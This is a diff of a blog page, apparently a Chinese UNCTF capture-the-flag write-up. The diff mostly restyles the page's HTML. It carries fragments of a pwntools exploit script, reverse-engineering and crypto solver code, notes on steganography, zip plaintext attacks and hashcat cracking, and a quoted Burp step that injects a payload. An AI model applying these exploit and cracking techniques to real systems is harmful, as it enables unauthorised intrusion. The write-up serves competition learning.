+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> pwn </span><span style="color:#F97583">import</span><span style="color:#F97583"> *</span></span>
 <span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> ctypes </span><span style="color:#F97583">import</span><span style="color:#F97583"> *</span></span>
 <span class="line"><span style="color:#E1E4E8">elf </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> cdll.LoadLibrary(</span><span style="color:#9ECBFF">'libc.so.6'</span><span style="color:#E1E4E8">)</span></span>
 <span class="line"></span>
@@ -466,16 +466,16 @@ burp 截包将上面 payload 加在 post 的答案后面重发
 <span class="line"><span style="color:#E1E4E8">flag </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> conn.recvall()</span></span>
 <span class="line"><span style="color:#79B8FF">print</span><span style="color:#E1E4E8">(</span><span style="color:#9ECBFF">''</span><span style="color:#E1E4E8">.join(</span><span style="color:#79B8FF">list</span><span style="color:#E1E4E8">), tf, flag)</span></span>
 <span class="line"></span></code></pre></div></div>
-<p><img src="/img/5acef8e448c64377994a0838d9df83b0-1689254352850-274.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/5acef8e448c64377994a0838d9df83b0-1689254352850-274.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h2 id="re">re</h2>
 <h3 id="whereisyourkey-广东海洋大学">whereisyourkey-广东海洋大学</h3>
 <p>先看 main
 建了个数组
 经过 ooooo 处理
 即为 flag
-<img src="/img/662707f47f814216a47389709123f9b4-1689254354631-277.webp" alt="在这里插入图片描述"></p>
-<p><img src="/img/f8aa18f899f34a8e8a3f987404631d35-1689254356279-280.webp" alt="在这里插入图片描述"></p>
-<div class="code-block-wrapper" data-lang="CPP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">CPP</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="cpp" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">#include</span><span style="color:#9ECBFF"> &#x3C;iostream></span></span>
+<img src="/img/662707f47f814216a47389709123f9b4-1689254354631-277.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
+<p><img src="/img/f8aa18f899f34a8e8a3f987404631d35-1689254356279-280.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
+<div class="code-block-wrapper" data-lang="C++" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">C++</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="cpp" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">#include</span><span style="color:#9ECBFF"> &#x3C;iostream></span></span>
 <span class="line"><span style="color:#F97583">using</span><span style="color:#F97583"> namespace</span><span style="color:#B392F0"> std</span><span style="color:#E1E4E8">;</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#F97583">int</span><span style="color:#B392F0"> ooooo</span><span style="color:#E1E4E8">(</span><span style="color:#F97583">int</span><span style="color:#FFAB70"> a1</span><span style="color:#E1E4E8">)</span></span>
@@ -517,10 +517,10 @@ burp 截包将上面 payload 加在 post 的答案后面重发
 <span class="line"><span style="color:#E1E4E8">    cout</span><span style="color:#F97583">&#x3C;&#x3C;</span><span style="color:#9ECBFF">"}"</span><span style="color:#E1E4E8">;</span></span>
 <span class="line"><span style="color:#E1E4E8">}</span></span></code></pre></div></div>
 <h3 id="ezzzzre-广东海洋大学">ezzzzre-广东海洋大学</h3>
-<p><img src="/img/0f5939a7be0f4b2d9b055c10187b1696-1689254358546-283.webp" alt="在这里插入图片描述">
+<p><img src="/img/0f5939a7be0f4b2d9b055c10187b1696-1689254358546-283.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 直接根据他的处理 flag = 2 * aHelloctf[i] - 69;
-<img src="/img/99e2c915020340ef922e7edd5e812b9e-1689254360548-286.webp" alt="在这里插入图片描述"></p>
-<div class="code-block-wrapper" data-lang="CPP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">CPP</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="cpp" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">#include</span><span style="color:#9ECBFF"> &#x3C;iostream></span></span>
+<img src="/img/99e2c915020340ef922e7edd5e812b9e-1689254360548-286.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
+<div class="code-block-wrapper" data-lang="C++" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">C++</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="cpp" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">#include</span><span style="color:#9ECBFF"> &#x3C;iostream></span></span>
 <span class="line"><span style="color:#F97583">using</span><span style="color:#F97583"> namespace</span><span style="color:#B392F0"> std</span><span style="color:#E1E4E8">;</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#F97583">int</span><span style="color:#B392F0"> main</span><span style="color:#E1E4E8">()</span></span>
@@ -543,7 +543,7 @@ burp 截包将上面 payload 加在 post 的答案后面重发
 莫斯解
 赛博厨子构造一手一把梭</p>
 <h3 id="md5-1-西南科技大学及-misc-小心海最后一步脚本">md5-1-西南科技大学<em>及 misc 小心海最后一步脚本</em></h3>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> hashlib </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> md5</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> hashlib </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> md5</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#6A737D">######这里是MD5-1的脚本</span></span>
 <span class="line"></span>
@@ -591,7 +591,7 @@ burp 截包将上面 payload 加在 post 的答案后面重发
 <span class="line"><span style="color:#79B8FF">print</span><span style="color:#E1E4E8">(flag)</span></span>
 <span class="line"></span></code></pre></div></div>
 <h3 id="md5-2-西南科技大学">md5-2-西南科技大学</h3>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> hashlib </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> md5</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> hashlib </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> md5</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#FFAB70">file</span><span style="color:#F97583"> =</span><span style="color:#79B8FF"> open</span><span style="color:#E1E4E8">(</span><span style="color:#9ECBFF">"out.txt"</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'r'</span><span style="color:#E1E4E8">)</span></span>
 <span class="line"><span style="color:#E1E4E8">line </span><span style="color:#F97583">=</span><span style="color:#FFAB70"> file</span><span style="color:#E1E4E8">.readlines()</span></span>
@@ -623,7 +623,7 @@ burp 截包将上面 payload 加在 post 的答案后面重发
 <span class="line"></span></code></pre></div></div>
 <h3 id="caesar-西南科技大学">caesar-西南科技大学</h3>
 <p>凯撒换表 base</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#6A737D">## B6vAy{dhd_AOiZ_KiMyLYLUa_JlL/HY}</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#6A737D">## B6vAy{dhd_AOiZ_KiMyLYLUa_JlL/HY}</span></span>
 <span class="line"><span style="color:#6A737D">## UNCTF{w0w_Th1s_d1fFerent_c4eSar}</span></span>
 <span class="line"><span style="color:#6A737D">## ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/</span></span>
 <span class="line"><span style="color:#6A737D">## K=+19</span></span>
@@ -664,7 +664,7 @@ UNCTF{GOD_YOU_KNOW_PLAYFAIR}
 也不知道是故意需要修改的还是
 我有那个细节错了
 反正能做出来不管了</p>
-<p><img src="/img/5c5010e18e2f4d3a841b814c68ed26cb-1689254364821-289.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/5c5010e18e2f4d3a841b814c68ed26cb-1689254364821-289.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="multi-table-西南科技大学">Multi table-西南科技大学</h3>
 <p>略修改加密算法
 使其输出<code>table,base_table.index(flag[i])</code>来得到其他无关随机数的固定数据
@@ -683,7 +683,7 @@ UNCTF{GOD_YOU_KNOW_PLAYFAIR}
 <span class="line"><span style="color:#E1E4E8">	解密 -->key</span></span>
 <span class="line"><span style="color:#E1E4E8">	table行 -->table列 --c--> base_table列 --> flag</span></span>
 <span class="line"><span style="color:#E1E4E8">	key --> table行</span></span></code></pre>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> string </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> ascii_uppercase</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> string </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> ascii_uppercase</span></span>
 <span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> binascii </span><span style="color:#F97583">import</span><span style="color:#E1E4E8"> b2a_hex,a2b_hex</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#E1E4E8">flag </span><span style="color:#F97583">=</span><span style="color:#9ECBFF"> ''</span></span>
@@ -719,18 +719,18 @@ rsa 好多解应该是基础的 rsa，想拿工具试试来，苦于不咋会用
 <h3 id="magic_word-西南科技大学">magic_word-西南科技大学</h3>
 <p>提示都送到嘴边了
 直接零宽一把梭
-<img src="/img/0fbd2358651b411291963e0fb443c135-1689254371995-292.webp" alt="在这里插入图片描述"></p>
+<img src="/img/0fbd2358651b411291963e0fb443c135-1689254371995-292.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="syslog-浙江师范大学">syslog-浙江师范大学</h3>
 <p>打开是个系统日志文件
 寻找敏感信息例如
 发现能搜索到 password
-<img src="/img/6c47289892b34d779b7126e5f4f722e2-1689254374328-295.webp" alt="在这里插入图片描述">
+<img src="/img/6c47289892b34d779b7126e5f4f722e2-1689254374328-295.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 解 base 得到压缩包密码
 秒出</p>
 <h3 id="in_the_morse_garden-陆军工程大学">In_the_Morse_Garden-陆军工程大学</h3>
 <p>pdf 发现隐藏字符
 赛博厨子构造一手
-<img src="/img/72b442bc2ce34196b84d90bda5cc0160-1689254375586-298.webp" alt="在这里插入图片描述"></p>
+<img src="/img/72b442bc2ce34196b84d90bda5cc0160-1689254375586-298.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="芝麻开门-广东海洋大学">芝麻开门-广东海洋大学</h3>
 <p>txt 下面有段 base
 a2V5MQ==
@@ -745,7 +745,7 @@ a2V5MQ==
 <p>misc 刷的文档题不多，还没大见过放在 xml 里的，我太菜了，还好知道这个知识点
 但那道社什么社这么多解是真没想到，没对上脑电波？</p>
 </blockquote>
-<p><img src="/img/91f5d9468dc3475a87e29aee97075cd0-1689254380855-301.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/91f5d9468dc3475a87e29aee97075cd0-1689254380855-301.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="zhiyin">zhiyin</h3>
 <blockquote>
 <p>小~黑子！</p>
@@ -754,7 +754,7 @@ a2V5MQ==
 逆过来
 Go_p1ay（那个 1 和 l 我当时都没发现，还有下划线也没划清楚，傻乎乎试了半天）
 下半段 zhiyinhex 里发现<code>.-</code>莫斯出
-<img src="/img/def310ca152344c6bd76b05d5a7d94ea-1689254383030-304.webp" alt="在这里插入图片描述"></p>
+<img src="/img/def310ca152344c6bd76b05d5a7d94ea-1689254383030-304.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="巨鱼-河南理工大学">巨鱼-河南理工大学</h3>
 <p>上来 binwalk 下
 出来个压缩包
@@ -774,14 +774,14 @@ Go_p1ay（那个 1 和 l 我当时都没发现，还有下划线也没划清楚�
 再试 C6H6Cl6 还不对
 脑洞一开 666
 flag get√
-<img src="/img/c00d5693a42e44f8a13e9548ea78faaf-1689254384944-307.webp" alt="在这里插入图片描述"></p>
+<img src="/img/c00d5693a42e44f8a13e9548ea78faaf-1689254384944-307.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="清和-fan-江西警察学院">清和 fan-江西警察学院</h3>
-<p><img src="/img/753148ef28944da884964c67e763cb49-1689254386910-310.webp" alt="在这里插入图片描述">
+<p><img src="/img/753148ef28944da884964c67e763cb49-1689254386910-310.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 先是注释提示社工
 很容易找到
 解压缩
 lsb 隐写
-<img src="/img/b338b41d3b174d5b957cf794d9693c34-1689254388637-313.webp" alt="在这里插入图片描述">
+<img src="/img/b338b41d3b174d5b957cf794d9693c34-1689254388637-313.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 得到第二层密码
 发现段 wav 文件
 听了下，这频率感觉像 sstv</p>
@@ -797,7 +797,7 @@ kali 临时现装 sstv 出了点 bug
 识别了好几次
 出来个微糊的</p>
 </blockquote>
-<p><img src="/img/456f8bb9551647fb83cba89b5e7d8988-1689254390452-316.webp" alt="在这里插入图片描述">
+<p><img src="/img/456f8bb9551647fb83cba89b5e7d8988-1689254390452-316.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 flag get√</p>
 <blockquote>
 <p>清和是吧，<del>举办了</del></p>
@@ -807,9 +807,9 @@ flag get√</p>
 hashcat 跑了好几分钟
 发现密码就是这
 <span class="blog-psw" title="你知道的太多了">小丑竟是我自己</span>
-<img src="/img/9b3a6706674948618b93080de2645641-1689254393576-319.webp" alt="在这里插入图片描述">
+<img src="/img/9b3a6706674948618b93080de2645641-1689254393576-319.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 零宽换了几个方式，终于出了（文件零宽)</p>
-<p><img src="/img/d558234decca4bad958098f167bde455-1689254395921-322.webp" alt="在这里插入图片描述">
+<p><img src="/img/d558234decca4bad958098f167bde455-1689254395921-322.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 结果，这不是下一层密码
 看了眼 hint
 crc 不一样
@@ -819,7 +819,7 @@ crc 不一样
 把零宽的部分删了
 发现正好
 明文攻击
-<img src="/img/66c33e1e04534881808eb055f1283f6e-1689254399345-325.webp" alt="在这里插入图片描述">
+<img src="/img/66c33e1e04534881808eb055f1283f6e-1689254399345-325.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 然后再用上面一层零宽解出来的解密码
 flag get
 颓废~（这个题是拖得最长的，不乐)</p>
@@ -836,7 +836,7 @@ flag get
 切片 32 位
 再改下 md5-1 的脚本==细看的话去 cypto 区 md5-1 看吧
 直出
-<img src="/img/bc71bba99a2d4166b17d14b2bdb66917-1689254401620-328.webp" alt="在这里插入图片描述"></p> </div> </div> <!-- 标签列表 --> <div class="mt-8 pt-5 border-t border-[var(--border-subtle)] flex flex-wrap items-center gap-2" data-pagefind-ignore="all"> <svg width="1em" height="1em" viewBox="0 0 24 24" class="w-4 h-4 text-[var(--primary)]" data-icon="lucide:tags">   <use href="#ai:lucide:tags"></use>  </svg> <a href="/tags/unctf/" class="px-3 py-1 rounded-full text-xs font-medium bg-[var(--primary-soft)] text-[var(--primary-hover)] hover:bg-[var(--primary)] hover:text-white transition-colors">
+<img src="/img/bc71bba99a2d4166b17d14b2bdb66917-1689254401620-328.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p> </div> </div> <!-- 标签列表 --> <div class="mt-8 pt-5 border-t border-[var(--border-subtle)] flex flex-wrap items-center gap-2" data-pagefind-ignore="all"> <svg width="1em" height="1em" viewBox="0 0 24 24" class="w-4 h-4 text-[var(--primary)]" data-icon="lucide:tags">   <use href="#ai:lucide:tags"></use>  </svg> <a href="/tags/unctf/" class="px-3 py-1 rounded-full text-xs font-medium bg-[var(--primary-soft)] text-[var(--primary-hover)] hover:bg-[var(--primary)] hover:text-white transition-colors">
 #unctf </a><a href="/tags/web/" class="px-3 py-1 rounded-full text-xs font-medium bg-[var(--primary-soft)] text-[var(--primary-hover)] hover:bg-[var(--primary)] hover:text-white transition-colors">
 #web </a><a href="/tags/misc/" class="px-3 py-1 rounded-full text-xs font-medium bg-[var(--primary-soft)] text-[var(--primary-hover)] hover:bg-[var(--primary)] hover:text-white transition-colors">
 #misc </a><a href="/tags/pwn/" class="px-3 py-1 rounded-full text-xs font-medium bg-[var(--primary-soft)] text-[var(--primary-hover)] hover:bg-[var(--primary)] hover:text-white transition-colors">
